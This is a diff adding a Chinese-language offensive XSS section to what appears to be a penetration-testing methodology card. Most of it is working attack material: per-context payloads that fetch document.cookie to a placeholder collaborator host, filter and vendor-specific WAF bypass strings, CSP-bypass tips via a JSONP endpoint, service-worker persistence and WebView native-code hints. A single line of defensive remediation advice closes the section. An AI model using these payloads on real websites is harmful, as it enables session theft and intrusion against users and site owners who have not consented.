@@ -145,6 +145,53 @@ jq -r 'select(.p|test("HIT-|/x$|/ul")) | [.t,.cip,.ref,(.len|tostring)] | @tsv' 
 # 真命中：Referer 含后台域名（如 https://admin.<target>/...）、body 里有 JSON/HTML；噪音：/favicon.ico、空 Referer、扫描器 UA、cip 是我的 IP
 ```
 
+### 补充：offensive-xss 的可执行细节
+
+**先判上下文再选句子（一句话一张表，别背整本 payload）**
+
+```text
+HTML 上下文:   <script>fetch('https://<COLLAB>/?c='+document.cookie)</script>
+属性上下文:   " autofocus onfocus=fetch('https://<COLLAB>/?c='+document.cookie) x="
+JS 上下文:     ';fetch('https://<COLLAB>/?c='+document.cookie);//
+CSS 上下文:   </style><script>fetch('https://<COLLAB>/?c='+document.cookie)</script>
+URL 上下文:   javascript:fetch('https://<COLLAB>/?c='+document.cookie)
+```
+
+**过滤器绕过三档**
+
+```text
+标签被删一次:  <scr<script>ipt>alert(1)</script>   <scrscriptipt>alert(1)</scrscriptipt>   <script x>alert(1)</script>
+字符串被拦:    eval(atob('YWxlcnQoMSk='))   eval(String.fromCharCode(97,108,101,114,116,40,49,41))   top['al'+'ert'](1)
+括号被拦:      alert`1`   <img src=x onerror=alert`1`>   javascript:alert`1`
+```
+
+**WAF 指纹对应的具体 payload**（报告里写清命中了哪一类）
+
+```html
+<svg><animateTransform onbegin=alert`1`>                                  <!-- Cloudflare(2024-2025) -->
+<img src=x onerror="\u0061lert(1)">                                       <!-- Akamai，Unicode 归一化 -->
+<iframe src="data:text/html,%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%31%29%3C%2F%73%63%72%69%70%74%3E">   <!-- AWS WAF，嵌套编码 -->
+<img src=x onerror="&#x61;&#x6C;&#x65;&#x72;&#x74;(1)">                  <!-- Imperva，HTML 实体 -->
+<svg/onload=alert(1)//   <marquee onstart=alert(1)>                       <!-- F5 BIG-IP -->
+<base href="javascript:/a/-alert(1)//">                                   <!-- Wordfence(WP) -->
+<a href="j&Tab;a&Tab;v&Tab;asc&Tab;r&Tab;ipt:alert&lpar;1&rpar;">x</a>    <!-- 制表符/实体混排 -->
+```
+
+**CSP 弱点先看三条**：`script-src 'unsafe-inline'`（直接内联）、`script-src` 里出现**用户可控**的域（策略注入）、白名单域上有 JSONP 回调（`https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)`）。有 `nonce` + `strict-dynamic` 时，改从「能被信任脚本加载的 gadget」入手。
+
+**四条现代面（本卡 §3 的上传/SVG 之外）**：
+
+- **Service Worker 注册**：`navigator.serviceWorker.register("/evil-sw.js")` —— 一旦注册成功，之后该 origin 的**所有请求**都被它接管（持久，且比 XSS 更隐蔽）。
+- **Web App Manifest**：`{"start_url":"javascript:alert(document.cookie)","name":"<img src=x onerror=alert(1)>"}`。
+- **通知体渲染**：`registration.showNotification("x",{body:"<img src=x onerror=alert(1)>"})` —— 通知面板里 HTML 未转义即执行。
+- **`speculationrules` 预取**：`{"prefetch":[{"source":"list","urls":["https://victim/xss?payload=<script>"]}]}`，预取会以受害者身份把带 payload 的 URL 打一遍。
+
+**移动端 WebView（若目标有 App）**：`addJavascriptInterface` 暴露了原生方法 → JS 直接调 `Android.exec('…')` = 原生 RCE；`loadDataWithBaseURL("file:///android_asset/", userContent, "text/html", …)` 是通用 XSS；iOS `evaluateJavaScript("alert('\(userInput)')")` 同类。
+
+**原型污染 → XSS**：先污染 `Object.prototype`（`?__proto__[src]=…`），再等前端把污染值当 `script.src`/`innerHTML` 用——单点污染不成，必须找到消费点。
+
+**防御侧对照（写修复建议用）**：`Sanitizer()`/`setHTML`、`require-trusted-types-for 'script'`、`script-src 'nonce-…' 'strict-dynamic'` + `object-src 'none'` + `base-uri 'none'`、以及非 GET 的跨站请求一律 `Sec-Fetch-Site: cross-site` 拒绝。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
